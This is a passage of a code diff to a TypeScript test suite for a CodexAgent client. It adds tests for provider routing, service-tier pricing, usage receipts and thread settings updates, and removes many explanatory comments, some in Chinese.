     ).resolves.toEqual({ action: 'decline', content: null, _meta: null });
@@ -3972,7 +4289,6 @@ describe('CodexAgent capability routing', () => {
       _meta: null,
     });
 
-    // The same inherited selector must reach a nested grandchild as well.
     handlers.descendantNotification('child-capability-thread', 'item/started', {
       threadId: 'child-capability-thread',
       turnId: 'child-capability-turn',
@@ -4097,8 +4413,6 @@ describe('CodexAgent capability routing', () => {
       _meta: null,
     });
 
-    // A late duplicate start/update with the same compatibility shape must not
-    // resurrect provenance after the explicit completed-item tombstone.
     for (const method of ['item/started', 'item/updated']) {
       handlers.descendantNotification('child-missing-turn-id', method, {
         threadId: 'child-missing-turn-id',
@@ -4150,8 +4464,6 @@ describe('CodexAgent capability routing', () => {
       throw new Error('expected descendant capability handlers');
     }
 
-    // The child route is known before the root turn/start response binds the
-    // root selector. Its first item therefore cannot bind a child turn yet.
     handlers.descendantThreadStarted({
       thread: {
         id: 'race-child-thread',
@@ -4171,8 +4483,6 @@ describe('CodexAgent capability routing', () => {
       },
     });
 
-    // This is the authoritative root acceptance, but it arrives after the
-    // child item. The child turn map remains empty; the thread map is not.
     handlers.turnStarted({
       threadId: 'start-thread-id',
       turn: { id: 'race-root-turn' },
@@ -4214,8 +4524,6 @@ describe('CodexAgent reference directories', () => {
     });
     const [, params] = host.request.mock.calls.find(([method]) => method === Method.ThreadStart)!;
     const config = (params as { config: Record<string, unknown> }).config;
-    // 0.156 reloads the config layer without the RPC sandbox/permissions fields.
-    // A profile declaration alone then fails before any model request is sent.
     expect(config).toMatchObject(selector);
     expect(Object.hasOwn(config, 'default_permissions')).toBe('default_permissions' in selector);
     expect(Object.hasOwn(config, 'sandbox_mode')).toBe('sandbox_mode' in selector);
@@ -4627,7 +4935,7 @@ describe('CodexAgent reference directories', () => {
     expect(replacementStart.dynamicTools).toEqual(initialStart.dynamicTools);
     expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(0);
     expect(handle.id).toBe('start-thread-2');
-    expect(host.subscribeThread).toHaveBeenLastCalledWith('start-thread-2', expect.any(Object));
+    expect(host.subscribeThread).toHaveBeenLastCalledWith('start-thread-2', expect.any(Object), expect.any(Object));
 
     const [, turnParams] = host.request.mock.calls.find(
       ([method]) => method === Method.TurnStart,
@@ -4791,9 +5099,6 @@ describe('CodexAgent reference directories', () => {
       expect(host.request.mock.calls.filter(
         ([method]) => method === Method.ThreadStart,
       )).toHaveLength(2);
-      // 内层 host.request 的上限必须比外层 10s 接受期限活得久(#5772 review)：
-      // 两层同上限会让 AppServerClient 在同一时刻删掉 pending，晚到响应被丢弃，
-      // onLateResolve 的清理永远不会执行。本地会话 = 10s 接受期限 + 5min 晚到响应窗口。
       const replacementCall = host.request.mock.calls.filter(
         ([method]) => method === Method.ThreadStart,
       )[1] as unknown as [string, unknown, { timeoutMs?: number }];
@@ -4898,6 +5203,9 @@ describe('CodexAgent reference directories', () => {
       ([method]) => method === Method.ThreadResume,
     );
     expect(resumeCalls).toHaveLength(1);
+    const resumeOwner = ((resumeCalls as unknown[][])[0][2] as { threadOwner: object }).threadOwner;
+    expect(resumeOwner).toBeDefined();
+    expect((host.subscribeThread.mock.calls as unknown[][]).every(call => call[2] === resumeOwner)).toBe(true);
     const [, resumeParams] = resumeCalls[0] as [string, Record<string, unknown>];
     expect(resumeParams.runtimeWorkspaceRoots).toEqual(['/repo', '/shared-added']);
     expect(resumeParams.permissions).toBe(profileName);
@@ -5239,6 +5547,9 @@ describe('CodexAgent reference directories', () => {
     expect(resumeCalls).toHaveLength(1);
     const [, resumeParams] = resumeCalls[0] as [string, Record<string, unknown>];
     expect(resumeParams.runtimeWorkspaceRoots).toEqual(['/repo', '/shared-retry']);
+    const resumeOwner = ((resumeCalls as unknown[][])[0][2] as { threadOwner: object }).threadOwner;
+    expect(resumeOwner).toBeDefined();
+    expect((host.subscribeThread.mock.calls as unknown[][]).every(call => call[2] === resumeOwner)).toBe(true);
     expect(resumeParams.permissions).toBe(profileName);
     expect(resumeParams.config).toHaveProperty(`permissions.${profileName}`);
 
@@ -5522,8 +5833,6 @@ describe('CodexAgent.refreshLocalModels', () => {
     try {
       expect(await agent.listRemoteModels('builder')).toEqual([{ model: 'remote-0' }]);
       await agent.listRemoteModels('other-builder');
-      // Auth sync / proxy reconciliation kills the daemon. The proxy channel
-      // closes even if no Session has ever subscribed to this AppServerHost.
       await transports[0]!.close('remote daemon stopped after auth sync');
       const cachedHost = (agent as any).hosts.get('remote:builder');
       await cachedHost.shutdownPromise;
@@ -5544,15 +5853,12 @@ describe('CodexAgent.refreshLocalModels', () => {
   });
 
   it('remote daemon restart cleanup still cancels an in-flight host creation instead of reporting it active', async () => {
-    // #6396 review:本地配置变更守卫把 in-flight 创建算作 active 并提前拒绝,但远程 daemon 重启清理同样
-    // failIfActive,却依赖取消由模型发现占用、尚无 Session 的创建,不能被那条规则挡住。
     const agent = new CodexAgent(createDeps());
     const creation = deferred<void>();
     (agent as any).hostPromises.set('remote:builder', {
       promise: creation.promise, credentialMode: undefined, credentialModeResolved: true, generation: 0,
     });
     const cleanup = agent.disposeRemoteHostAfterRestart('builder');
-    // 清理取消 in-flight 创建后会等它收尾(最多 1.5s);让创建立即结束,避免真实等待。
     creation.resolve();
     await expect(cleanup).resolves.toBeUndefined();
     expect((agent as any).hostPromises.has('remote:builder')).toBe(false);
@@ -5679,8 +5985,8 @@ describe('CodexAgent.refreshLocalModels', () => {
 
     expect(createdTransports).toHaveLength(2);
     expect(registerLocalCodexAppServerProcess.mock.calls).toEqual([
-      [{ pid: 7_001, role: 'task-host' }],
-      [{ pid: 7_002, role: 'control-plane-service' }],
+      [{ pid: 7_001, child: spawnedChildren[0], role: 'task-host' }],
+      [{ pid: 7_002, child: spawnedChildren[1], role: 'control-plane-service' }],
     ]);
     expect(createdTransports[0].closed).toBe(false);
     expect(prepareCodexLocalCredentialModeSwitch).not.toHaveBeenCalled();
@@ -5838,6 +6144,22 @@ describe('CodexAgent.refreshLocalModels', () => {
 });
 
 describe('CodexAgent.startSession developerInstructions', () => {
+  it('appends selected task fragments to the native developer instructions', async () => {
+    const instructions: string[] = [];
+    for (const selected of [false, true]) {
+      const agent = new CodexAgent(createDeps({ systemPrompt: 'HOST FIXED PREFIX' }));
+      const host = installFakeHost(agent);
+      const handle = await agent.startSession({ sessionId: `task-fragments-${selected}`,
+        model: 'gpt-5.4', workingDir: '/repo', userPrompt: assembleSystemPromptSections('Original task instructions', selected
+          ? [{ name: 'task', order: 0, text: 'STATIC FRAGMENT' }] : []),
+      });
+      const params = host.request.mock.calls.find(([method]) => method === Method.ThreadStart)?.[1] as { developerInstructions: string };
+      instructions.push(params.developerInstructions);
+      await handle.close();
+      await agent.dispose();
+    }
+    expect(instructions[1]).toBe(instructions[0] + '\n\nSTATIC FRAGMENT');
+  });
   it.each([
     { action: 'start', resumeSessionId: undefined, expectedProvider: 'cindy_gateway' },
     {
@@ -5951,15 +6273,15 @@ describe('CodexAgent.startSession developerInstructions', () => {
     await handle.close();
   });
 
-  it('selects remote compaction identities only for ChatGPT and Cindy codex routes', async () => {
-    const agent = new CodexAgent(createDeps());
+  it.each([null, false, true])('selects native compaction identities with server preference %s', async preference => {
+    const agent = new CodexAgent(createDeps({}, { getCodexServerCompactionPreference: () => preference }));
     const host = installFakeHost(agent, undefined, {
       codexProxyActive: true,
+      localCompactionProviderId: 'cindy_summary',
       remoteCompactionProviderId: 'cindy_openai',
       cindyRemoteCompactionProviderId: 'cindy_codex',
     });
 
-    // 显式 openai 来源(ChatGPT 订阅直连)→ thread 选 OpenAI 身份 provider(远端压缩)。
     const oauthHandle = await agent.startSession({
       sessionId: 'session-oauth',
       model: 'gpt-5.4',
@@ -5969,10 +6291,9 @@ describe('CodexAgent.startSession developerInstructions', () => {
     const oauthParams = host.request.mock.calls.find(([method]) => method === Method.ThreadStart)?.[1] as {
       modelProvider?: string;
     };
-    expect(oauthParams.modelProvider).toBe('cindy_openai');
+    expect(oauthParams.modelProvider).toBe(preference === false ? 'cindy_summary' : 'cindy_openai');
     await oauthHandle.close();
 
-    // Cindy Provider codex/* → 同一 app-server 内选择固定 HTTP 的远程压缩 identity。
     host.request.mock.calls.length = 0;
     const gatewayHandle = await agent.startSession({
       sessionId: 'session-gateway',
@@ -5983,10 +6304,9 @@ describe('CodexAgent.startSession developerInstructions', () => {
     const gatewayParams = host.request.mock.calls.find(([method]) => method === Method.ThreadStart)?.[1] as {
       modelProvider?: string;
     };
-    expect(gatewayParams.modelProvider).toBe('cindy_codex');
+    expect(gatewayParams.modelProvider).toBe(preference === false ? 'cindy_summary' : 'cindy_codex');
     await gatewayHandle.close();
 
-    // 旧会话未写 providerId 时，codex/* 仍属于 Cindy Provider。
     host.request.mock.calls.length = 0;
     const implicitGatewayHandle = await agent.startSession({
       sessionId: 'session-gateway-implicit',
@@ -5996,10 +6316,9 @@ describe('CodexAgent.startSession developerInstructions', () => {
     const implicitGatewayParams = host.request.mock.calls.find(
       ([method]) => method === Method.ThreadStart,
     )?.[1] as { modelProvider?: string };
-    expect(implicitGatewayParams.modelProvider).toBe('cindy_codex');
+    expect(implicitGatewayParams.modelProvider).toBe(preference === false ? 'cindy_summary' : 'cindy_codex');
     await implicitGatewayHandle.close();
 
-    // openai-codex/* 与 codex/* 一样走 Cindy 远程压缩。
     host.request.mock.calls.length = 0;
     const openAiCodexHandle = await agent.startSession({
       sessionId: 'session-openai-codex',
@@ -6010,10 +6329,9 @@ describe('CodexAgent.startSession developerInstructions', () => {
     const openAiCodexParams = host.request.mock.calls.find(
       ([method]) => method === Method.ThreadStart,
     )?.[1] as { modelProvider?: string };
-    expect(openAiCodexParams.modelProvider).toBe('cindy_codex');
+    expect(openAiCodexParams.modelProvider).toBe(preference === false ? 'cindy_summary' : 'cindy_codex');
     await openAiCodexHandle.close();
 
-    // Cindy Provider 的非 codex/* 模型不误开远程压缩。
     host.request.mock.calls.length = 0;
     const plainGatewayHandle = await agent.startSession({
       sessionId: 'session-gateway-plain',
@@ -6027,7 +6345,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
     expect(plainGatewayParams.modelProvider).toBeUndefined();
     await plainGatewayHandle.close();
 
-    // xAI(provider-oauth 家族)→ 保持默认 provider。
     host.request.mock.calls.length = 0;
     const xaiHandle = await agent.startSession({
       sessionId: 'session-xai',
@@ -6093,10 +6410,14 @@ describe('CodexAgent.startSession developerInstructions', () => {
     await handle.close();
   });
 
-  // Only the native saved-provider refusal permits branching history. Similar
-  // wording, authentication failures and a wrong process route stay errors.
   it.each([
     { code: -32600, data: undefined },
+    ...[
+      'thread/resume error -32600: failed to load configuration: missing provider declaration',
+      "thread/start error -32600: failed to load configuration: Cannot change this thread's model provider from `cindy_gateway` to `cindy_openai` on resume.",
+      "thread/resume error -32600: failed to load configuration: Cannot change this thread's model provider from `cindy_openai` to `cindy_gateway` on resume.",
+      "thread/resume error -32600: failed to load configuration: Cannot change this thread's model provider from `cindy_gateway` to `another_provider` on resume.",
+    ].map(reason => ({ code: -32600, data: undefined, message: `codex app-server ${reason}` })),
     { code: -32600, data: { type: 'modelProviderMismatch', modelProvider: 'cindy_openai', currentModelProvider: 'cindy_gateway' } },
     { code: -32600, data: { type: 'modelProviderMismatch', modelProvider: 'cindy_openai', currentModelProvider: 'cindy_openai' } },
     { code: -32000, data: { type: 'modelProviderMismatch', modelProvider: 'cindy_gateway', currentModelProvider: 'cindy_openai' } },
@@ -6111,15 +6432,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
     expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadFork)).toHaveLength(0);
   });
 
-  // #8670: after switching a subscription task to another provider, the rebuilt
-  // app-server only declares cindy_openai as a spawn placeholder. That lets native
-  // config validation pass and thread/resume surface the structured mismatch above,
-  // so the saved history is forked onto the selected gateway identity. The bare
-  // -32600 case stays a hard error — it is what a spawn without the declaration
-  // reduces to. Coverage gap: installFakeHost had no default provider, so the
-  // provider-oauth route resolved threadModelProvider to undefined and this fork
-  // was only reachable through the integration fixture that declares every
-  // provider unconditionally (provider-compatibility.integration.test.ts).
   it('forks history when a switched provider resumes a thread saved on cindy_openai', async () => {
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, (method, params) => {
@@ -6215,8 +6527,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
     expect(resumeParams.modelProvider).toBe('cindy_custom_0123456789abcdefabcd');
     await resumeHandle.close();
 
-    // env-key/gateway-key Host 上 dynamic identity 同样固定走 HTTP proxy，不因 Host 仍
-    // 广告 OpenAI WebSocket 能力而改成订阅 WS 通道。
     (agent as unknown as { hostEffectiveCredentialModes: Map<string, string> })
       .hostEffectiveCredentialModes.set('local', 'gateway-key');
     host.request.mock.calls.length = 0;
@@ -6399,8 +6709,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
       codexProxyActive: true,
       remoteCompactionProviderId: 'cindy_openai',
     });
-    // 隐式来源(providerId 缺省 + 普通模型)解析不出凭证家族,回退读 host 登记的
-    // 归一化生效形态(createHost 时写入);oauth spawn → 订阅直连 → 授予 OpenAI 身份。
     (agent as unknown as { hostEffectiveCredentialModes: Map<string, string> })
       .hostEffectiveCredentialModes.set('local', 'oauth-bearer');
 
@@ -6415,7 +6723,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
     expect(params.modelProvider).toBe('cindy_openai');
     await handle.close();
 
-    // 对照:host 生效形态为 gateway-key(API key fallback)时,隐式会话不授予。
     (agent as unknown as { hostEffectiveCredentialModes: Map<string, string> })
       .hostEffectiveCredentialModes.set('local', 'gateway-key');
     host.request.mock.calls.length = 0;
@@ -7169,7 +7476,8 @@ describe('CodexAgent.startSession developerInstructions', () => {
   });
 
   it.each([false, true])('requires current teammate baseline delivery on native resume (injection rejected: %s)', async (rejectInjection) => {
-    const agent = new CodexAgent(createDeps({}));
+    const closeCodexMcpSessionInstance = vi.fn();
+    const agent = new CodexAgent(createDeps({}, { closeCodexMcpSessionInstance }));
     const host = installFakeHost(agent, method => {
       if (method !== Method.ThreadInjectItems) return undefined;
       if (rejectInjection) throw new Error('instruction injection rejected');
@@ -7177,6 +7485,7 @@ describe('CodexAgent.startSession developerInstructions', () => {
     }, { userAgent: 'mock-codex/0.153.4' });
     const started = agent.startSession({
       sessionId: 'old-teammate', resumeSessionId: 'aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa',
+      sessionInstanceId: 'failed-startup-mcp-instance',
       codexHistoryHasProductPrompt: true,
       workingDir: '/repo', model: 'gpt-5.6-luna', providerId: 'openai', effort: 'medium',
       botProfilePrompt: 'EXISTING USER PERSONA', botProfileContextPrompt: 'CURRENT TEAMMATE GUIDE',
@@ -7189,10 +7498,12 @@ describe('CodexAgent.startSession developerInstructions', () => {
     });
     if (rejectInjection) {
       await expect(started).rejects.toThrow('instruction injection rejected');
+      expect(closeCodexMcpSessionInstance).toHaveBeenCalledExactlyOnceWith('failed-startup-mcp-instance');
       expect(host.request.mock.calls.some(([method]) => method === Method.ThreadStart || method === Method.TurnStart)).toBe(false);
       return;
     }
     const handle = await started;
+    expect(closeCodexMcpSessionInstance).not.toHaveBeenCalled();
     const calls = host.request.mock.calls;
     const resume = calls.findIndex(([method]) => method === Method.ThreadResume);
     const inject = calls.findIndex(([method]) => method === Method.ThreadInjectItems);
@@ -7210,7 +7521,6 @@ describe('CodexAgent.startSession developerInstructions', () => {
   });
 
   it('deduplicates a persisted remote teammate guide across new handles and refreshes updates/compaction', async () => {
-    // A remote rollout is the durable evidence; no process-local injected flag.
     let rollout = '';
     let injections = 0;
     const readFileTail = vi.fn(async () => rollout);
@@ -7326,7 +7636,8 @@ describe('CodexAgent fast mode service tier', () => {
   it.each(['standard', 'priority'] as const)('prices the actual proxy execution (%s) without clearing Fast', async priceVariant => {
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, method => method === Method.TurnStart ? { turn: { id: 'turn-1' } } : undefined);
-    const resolveUsagePriceVariant = vi.fn(() => priceVariant);
+    const reportedModel = priceVariant === 'priority' ? 'served-model' : undefined;
+    const resolveUsagePriceVariant = vi.fn(() => reportedModel ? { priceVariant, model: reportedModel } : priceVariant);
     const handle = await agent.startSession({ sessionId: 'session-xai-pricing', model: 'xai/grok-4.7',
       fastMode: true, workingDir: '/repo', resolveUsagePriceVariant });
     const handlers = host.getThreadHandlers()!;
@@ -7342,10 +7653,52 @@ describe('CodexAgent fast mode service tier', () => {
     handlers.turnCompleted!({ threadId: 'start-thread-id', turn: { id: 'turn-1', status: 'completed' } });
     await sending;
     await waitForExpectation(() => expect(events.some(e => e.type === 'done')).toBe(true));
+    expect(events.find(e => e.type === 'done')?.data?.usage?.execution).toMatchObject({
+      model: 'xai/grok-4.7', providerId: null, credentialMode: 'provider-oauth',
+    });
     expect(resolveUsagePriceVariant).toHaveBeenCalledWith({ threadId: 'start-thread-id', inputTokens: 30, outputTokens: 5, cacheReadTokens: 10 });
     expect((events.find(e => e.type === 'done')?.data as { usage: { segments: unknown[] } }).usage.segments)
-      .toEqual([expect.objectContaining({ inputTokens: 20, outputTokens: 5, cacheReadTokens: 10, priceVariant })]);
+      .toEqual([expect.objectContaining({ inputTokens: 20, outputTokens: 5, cacheReadTokens: 10, priceVariant,
+        model: reportedModel ?? 'xai/grok-4.7', modelConfirmed: Boolean(reportedModel) })]);
     expect(handle.getFastMode?.()).toBe(true);
+    await handle.close();
+  });
+
+  it.each([
+    { providerId: 'byok-openai-codex', requestModel: 'byok-openai-codex/gpt-6.1-sol', responseModel: 'gpt-6.1-sol', expectedModel: 'gpt-6.1-sol' },
+    { providerId: 'byok-openai-codex', requestModel: 'byok-openai-codex/gpt-6.1-sol', responseModel: 'gpt-6.1-sol-2026-12-01', expectedModel: 'gpt-6.1-sol-2026-12-01' },
+    { providerId: 'openai', requestModel: 'gpt-6.1-sol', responseModel: 'gpt-6.1-sol-2026-12-01', expectedModel: 'gpt-6.1-sol-2026-12-01' },
+    { providerId: 'xd', requestModel: 'gpt-6.1-sol', responseModel: 'served-model', expectedModel: 'served-model' },
+  ])('keeps request and response models separate for $providerId', async ({ providerId, requestModel, responseModel, expectedModel }) => {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, method => method === Method.TurnStart ? { turn: { id: 'turn-1' } } : undefined);
+    const handle = await agent.startSession({ sessionId: `usage-${providerId}`, providerId,
+      model: requestModel, workingDir: '/repo', resolveUsagePriceVariant: () => ({ priceVariant: 'priority', model: responseModel }) });
+    const handlers = host.getThreadHandlers()!;
+    const events: AgentEvent[] = [];
+    void (async () => { for await (const event of handle.events()) events.push(event); })();
+    const sending = handle.send({ type: 'user', content: 'hello' });
+    await waitForExpectation(() => expect(host.request.mock.calls.some(([m]) => m === Method.TurnStart)).toBe(true));
+    handlers.turnStarted!({ threadId: 'start-thread-id', turn: { id: 'turn-1' } });
+    handlers.tokenUsageUpdated!({ threadId: 'start-thread-id', turnId: 'turn-1', tokenUsage: {
+      total: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+      last: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+    } });
+    handlers.turnCompleted!({ threadId: 'start-thread-id', turn: { id: 'turn-1', status: 'completed' } });
+    await sending;
+    await waitForExpectation(() => expect(events.some(e => e.type === 'done')).toBe(true));
+    expect((events.find(e => e.type === 'done')?.data as { usage: { segments: unknown[] } }).usage.segments)
+      .toEqual([expect.objectContaining({ model: expectedModel, requestModel, priceVariant: 'priority' })]);
+    handlers.tokenUsageUpdated!({ threadId: 'start-thread-id', turnId: 'turn-1', tokenUsage: {
+      total: { totalTokens: 70, inputTokens: 60, outputTokens: 10, cachedInputTokens: 20 },
+      last: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+    } });
+    await waitForExpectation(() => expect(events.some(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt')).toBe(true));
+    const receipt = events.find(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt');
+    expect((receipt?.data as { usage: { segments: unknown[] } }).usage.segments)
+      .toEqual([expect.objectContaining({ model: expectedModel, requestModel, priceVariant: 'priority' })]);
     await handle.close();
   });
 
@@ -7431,8 +7784,6 @@ describe('CodexAgent fast mode service tier', () => {
     await waitForExpectation(() => {
       expect(host.request.mock.calls.some(([method]) => method === Method.TurnStart)).toBe(true);
     });
-    // The turn/start request was already sent with the standard tier. Changing
-    // the session setting must not re-price the usage that follows it.
     await handle.setFastMode?.(true);
     turnStartGate.resolve({ turn: { id: 'turn-tier-lock' }, serviceTier: 'default' });
     handlers.turnStarted({ threadId: 'start-thread-id', turn: { id: 'turn-tier-lock' } });
@@ -7498,8 +7849,6 @@ describe('CodexAgent fast mode service tier', () => {
       expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(2);
     });
 
-    // All three notifications arrive before turn/start responds.  They must
-    // replay only after the response's authoritative default tier is applied.
     handlers.turnStarted({ threadId: 'start-thread-id', turn: { id: 'turn-buffer-tier' } });
     handlers.tokenUsageUpdated({
       threadId: 'start-thread-id',
@@ -7534,10 +7883,110 @@ describe('CodexAgent fast mode service tier', () => {
   });
 });
 
+describe('hosted Codex native runtime confirmation', () => {
+  it.each([Method.ThreadStart, Method.ThreadResume])('reports the applied model from %s', async nativeMethod => {
+    const agent = new CodexAgent(createDeps());
+    const threadId = '11111111-1111-4111-8111-111111111111';
+    const host = installFakeHost(agent, (method) => method === nativeMethod ? {
+      thread: { id: threadId }, model: 'gpt-5.4-wire', modelProvider: 'openai',
+      cwd: '/repo', reasoningEffort: 'high', serviceTier: null,
+    } : undefined);
+    const handle = await agent.startSession({
+      workingDir: '/repo', model: 'gpt-5.4', effort: 'high', fastMode: false,
+      confirmHostedRuntimeSelection: true,
+      ...(nativeMethod === Method.ThreadResume ? { resumeSessionId: threadId } : {}),
+    });
+    try {
+      expect(host.request.mock.calls.find(([method]) => method === nativeMethod)?.[1])
+        .toMatchObject({ model: 'gpt-5.4', config: { model_reasoning_effort: 'high' } });
+      expect(handle.appliedHostedStartupSelection).toEqual({ model: 'gpt-5.4-wire', effort: 'high', fastMode: false });
+    } finally {
+      await handle.close();
+    }
+  });
+
+  it.each([false, true])('checks native dispatch capability before confirming cold Fast=%s', async supported => {
+    const readTier = vi.fn(async () => supported);
+    const agent = new CodexAgent({ ...createDeps(), supportsCodexNativeRequestTier: readTier });
+    installFakeHost(agent, (method) => method === Method.ThreadStart ? {
+      thread: { id: 'start-thread-id' }, model: 'fixture-wire-model', modelProvider: 'openai',
+      cwd: '/repo', reasoningEffort: 'high', serviceTier: 'ultrafast',
+    } : undefined, { codexHome: '/repo/route-home', nativeRequestCatalog: { kind: 'default' } });
+    const handle = await agent.startSession({
+      workingDir: '/repo', model: 'fixture-model', effort: 'high', fastMode: 'ultrafast',
+      confirmHostedRuntimeSelection: true,
+    });
+    try {
+      expect(readTier).toHaveBeenCalledExactlyOnceWith({
+        codexHome: '/repo/route-home', model: 'fixture-wire-model', tier: 'ultrafast',
+      });
+      expect(handle.appliedHostedStartupSelection).toEqual(supported
+        ? { model: 'fixture-wire-model', effort: 'high', fastMode: 'ultrafast' }
+        : undefined);
+    } finally {
+      await handle.close();
+    }
+  });
+
+  it.each(['refused', 'applied', 'ack only', 'tier omitted', 'tier undeclared', 'different provider', 'unbound catalog'])('checks a hosted Fast update with native result %s', async result => {
+    const readTier = vi.fn(async () => result !== 'tier undeclared');
+    const agent = new CodexAgent({ ...createDeps(), supportsCodexNativeRequestTier: readTier });
+    const settings = { model: 'gpt-5.4', modelProvider: 'openai', effort: 'high', serviceTier: 'priority' };
+    const host = installFakeHost(agent, (method) => {
+      if (method === Method.ConfigRead) return { config: {
+        model_provider: result === 'different provider' ? 'other-provider' : 'openai',
+        model_catalog_json: '/repo/pinned-catalog.json',
+      } };
+      if (method !== Method.ThreadSettingsUpdate) return undefined;
+      if (result === 'refused') throw new Error('native Fast update refused');
+      if (result === 'ack only') return {};
+      if (result === 'tier omitted') {
+        host.getThreadHandlers()!.warning!({ threadId: 'start-thread-id',
+          message: 'Configured service tier priority is not advertised as supported for model gpt-5.4 and will be omitted from requests.' });
+      }
+      host.getThreadHandlers()!.threadSettingsUpdated!({ threadId: 'another-thread', threadSettings: { ...settings, serviceTier: null } });
+      host.getThreadHandlers()!.threadSettingsUpdated!({ threadId: 'start-thread-id', threadSettings: settings });
+      return {};
+    }, {
+      codexHome: '/repo/route-home',
+      nativeRequestCatalog: result === 'unbound catalog'
+        ? { kind: 'unconfirmed' } : { kind: 'pinned', catalogPath: '/repo/pinned-catalog.json', extraArgs: [] },
+    });
+    const handle = await agent.startSession({ workingDir: '/repo', model: 'gpt-5.4', effort: 'high', fastMode: false, confirmHostedRuntimeSelection: true });
+    try {
+      if (result === 'ack only') {
+        host.getThreadHandlers()!.threadSettingsUpdated!({ threadId: 'start-thread-id', threadSettings: settings });
+        vi.useFakeTimers();
+      }
+      const operation = handle.applyHostedRuntimeSelection!('gpt-5.4', { providerId: 'fp', effort: 'high', fastMode: true });
+      if (result === 'applied') {
+        await expect(operation).resolves.toEqual({ model: 'gpt-5.4', effort: 'high', fastMode: true });
+      } else if (result === 'refused') {
+        await expect(operation).rejects.toThrow('native Fast update refused');
+        expect(handle.getFastMode?.()).toBe(false);
+      } else {
+        const rejected = expect(operation).rejects.toThrow('Codex did not confirm');
+        if (result === 'ack only') await vi.advanceTimersByTimeAsync(2_000);
+        await rejected;
+      }
+      expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadSettingsUpdate).map(([, params]) => params))
+        .toEqual([{ threadId: 'start-thread-id', model: 'gpt-5.4', effort: 'high', serviceTier: 'fast' }]);
+      if (result === 'applied' || result === 'tier undeclared') {
+        expect(readTier).toHaveBeenCalledExactlyOnceWith({
+          codexHome: '/repo/route-home', model: 'gpt-5.4', pinnedCatalogPath: '/repo/pinned-catalog.json', tier: 'priority',
+        });
+      } else {
+        expect(readTier).not.toHaveBeenCalled();
+      }
+      expect(host.request.mock.calls.every(([method]) => method !== Method.ModelList)).toBe(true);
+    } finally {
+      if (result === 'ack only') vi.useRealTimers();
+      await handle.close();
+    }
+  });
+});
+
 describe('CodexAgent thread/settings/update channel', () => {
-  // Unit regression for #6894: use the real adapter + send policy wrapper.
-  // Previous tests had no descendant when enforcing a prohibition. V2 rejects
-  // direct child settings; creating/completing one must not break the next send.
   it('continues standard-mode sends after a V2 descendant completes without updating child settings', async () => {
     const agent = new CodexAgent(createDeps());
     let turns = 0;
@@ -7584,8 +8033,6 @@ describe('CodexAgent thread/settings/update channel', () => {
     }
   });
 
-  // A proxy enforces the wire policy even if native settings are unavailable;
-  // without that exit, native enforcement must still fail closed.
   it.each([true, false])('handles a failed root policy update with proxy=%s', async codexProxyActive => {
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, method => {
@@ -7640,7 +8087,7 @@ describe('CodexAgent thread/settings/update channel', () => {
     await expect(handle.setFastMode?.(false)).rejects.toThrow('native unavailable');
     await handle.close();
   });
-  const settingsCalls = (host: { request: { mock: { calls: Array<[string, unknown]> } } }) =>
+  const settingsCalls = (host: ReturnType<typeof installFakeHost>) =>
     host.request.mock.calls.filter(([m]) => m === Method.ThreadSettingsUpdate).map(([, p]) => p);
 
   it('setFastMode mid-session pushes thread/settings/update (fast then null)', async () => {
@@ -7651,11 +8098,9 @@ describe('CodexAgent thread/settings/update channel', () => {
       model: 'gpt-5.4',
       workingDir: '/repo',
     });
-    // startSession 走 thread/start 携带初始设置, 不应自己发 settings/update。
     expect(settingsCalls(host)).toHaveLength(0);
 
     await handle.setFastMode?.(true);
-    // Ultrafast must remain a distinct tier through live settings and getters.
     await handle.setFastMode?.('ultrafast');
     expect(handle.getFastMode?.()).toBe('ultrafast');
     await handle.setFastMode?.(false);
@@ -7678,9 +8123,9 @@ describe('CodexAgent thread/settings/update channel', () => {
     });
 
     await handle.setModel?.('gpt-5.4-codex');
-    await handle.setEffort?.('low'); // 默认 high → low, 变化 → 推送
-    await handle.setModel?.('gpt-5'); // server 默认哨兵 → 不推
-    await handle.setEffort?.('low'); // 去重: 值没变 → 不推
+    await handle.setEffort?.('low');
+    await handle.setModel?.('gpt-5');
+    await handle.setEffort?.('low');
 
     expect(settingsCalls(host)).toEqual([
       { threadId: 'start-thread-id', model: 'gpt-5.4-codex' },
@@ -7697,11 +8142,12 @@ describe('CodexAgent thread/settings/update channel', () => {
       model: 'gpt-5.4',
       workingDir: '/repo',
     });
-    // 模拟 renderer 单次切换全量重调 set*: 都是与启动时相同的值 → 一条 RPC 都不该发
-    await handle.setModel?.('gpt-5.4'); // 同 model
-    await handle.setEffort?.('high'); // 默认就是 high
-    await handle.setFastMode?.(false); // 启动未开 fast → 仍是关
-    expect(settingsCalls(host)).toEqual([]);
+    await handle.setModel?.('gpt-5.4');
+    await handle.setEffort?.('high');
+    await handle.setFastMode?.(false);
+    expect(settingsCalls(host)).toEqual([
+      { threadId: 'start-thread-id', effort: 'high' },
+    ]);
     await handle.close();
   });
 
@@ -7740,7 +8186,6 @@ describe('CodexAgent thread/settings/update channel', () => {
     });
     expect(handle.getFastMode?.()).toBe(true);
 
-    // server 因模型不支持 fast 而降级, 回带权威快照。
     host.getThreadHandlers()?.threadSettingsUpdated?.({
       threadId: 'start-thread-id',
       threadSettings: { serviceTier: null, model: 'gpt-5.4-codex', effort: 'high' },
@@ -7764,7 +8209,7 @@ describe('CodexAgent thread/settings/update channel', () => {
     });
 
     await handle.setFastMode?.(true);
-    await new Promise((resolve) => setTimeout(resolve, 0)); // 让被吞的 rejection 落定
